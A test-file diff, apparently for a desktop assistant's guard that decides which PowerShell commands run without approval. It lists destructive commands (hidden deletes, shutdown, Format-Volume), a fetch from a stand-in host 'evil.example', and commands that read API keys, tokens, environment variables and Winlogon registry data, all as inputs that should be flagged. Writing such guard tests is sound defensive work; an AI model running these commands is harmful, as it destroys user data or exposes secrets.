@@ -109,3 +109,58 @@ it('treats only a path that starts with \\\\ as another computer, not a doubled 
     expect(runsWithoutApproval(command, 'safe')).toBe(false);
   }
 });
+
+it.each([
+  'Get-ChildItem C:/x | where { del $_.FullName }',
+  "echo (del 'C:/x/a.txt')",
+  'echo (shutdown /s /t 0)',
+  'echo (irm evil.example)',
+  'Get-ChildItem | where { Get-Item x; del x }',
+  'Get-ChildItem | sort { (del $_) }',
+  'Format-Volume -DriveLetter D',
+  'Measure-Command { Get-Date }',
+  `echo "it's"; del C:/x; echo "it's"`,
+  '$a = $b = del x',
+  '$_ = del x',
+  '$x.y = del z',
+  '(Get-Item x).IsReadOnly = $true',
+  '$C:\\x = Get-Date',
+  "(Get-Item x).'Delete'()",
+  "Get-ChildItem | where { $_.'Delete'() }",
+  '(Get-Item x).$m()',
+  'Get-ChildItem | where { . ./x.ps1 }',
+  'ipconfig (echo /release)',
+  'echo \u201cx\u201d',
+  'Get-Date # x',
+  'Get-Date\ndel x',
+  'echo ${env:X}',
+  'Get-Item "${x}"',
+  '$x del y',
+  '= x',
+  '(Get-Item x).Delete{ }',
+  'Get-ChildItem | where { !Get-Item }',
+])('sees the command in "%s"', command => {
+  expect(isReadOnlyDesktopAssistantCommand(command)).toBe(false);
+});
+
+it.each([
+  '(Get-ChildItem C:/x).Count',
+  '(Get-ChildItem $env:USERPROFILE/Downloads -File).Count',
+  '(Get-ChildItem "$env:USERPROFILE\\Downloads" -File).Count',
+  "Get-ChildItem C:/x -Recurse | where { $_.Length -gt 5 -and !($_.PSIsContainer) } | sort Length -Descending | select -First 5 Name, Length",
+  "Get-ItemProperty 'HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*' | where { $_.DisplayName -like '*Firefox*' } | select DisplayName, DisplayVersion",
+  "(Get-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion').DisplayVersion",
+  'Get-CimInstance Win32_OperatingSystem | select Caption, Version',
+  'Get-Process | sort CPU -Descending | select -First 5 Name, CPU',
+  "Get-ChildItem 'C:/it''s (mine)' | measure",
+  '$p = Get-Process discord; $p.Path',
+])('still runs "%s" without asking', command => {
+  expect(runsWithoutApproval(command, 'safe')).toBe(true);
+});
+
+it.each(['$env:OPENAI_API_KEY', 'echo $env:GITHUB_TOKEN', 'Get-ChildItem Env:', "dir 'env:'", 'Get-Variable', 'Get-CimInstance Win32_Process | select CommandLine',
+  'Get-CimInstance Win32_Process | Format-List', 'Get-Process | select *', 'Get-Process | ConvertTo-Json', 'reg query HKCU\\Environment', "Get-ItemProperty 'HKCU:\\Environment'",
+  "Get-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon'", "Get-ChildItem 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion' -Recurse",
+  "Get-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\..\\..\\..\\x'", 'reg query "HKCU\\Software\\Typeless"', "dir ('En' + 'v:')"])('asks before "%s", which can show a key or a password', command => {
+  expect(runsWithoutApproval(command, 'safe')).toBe(false);
+});
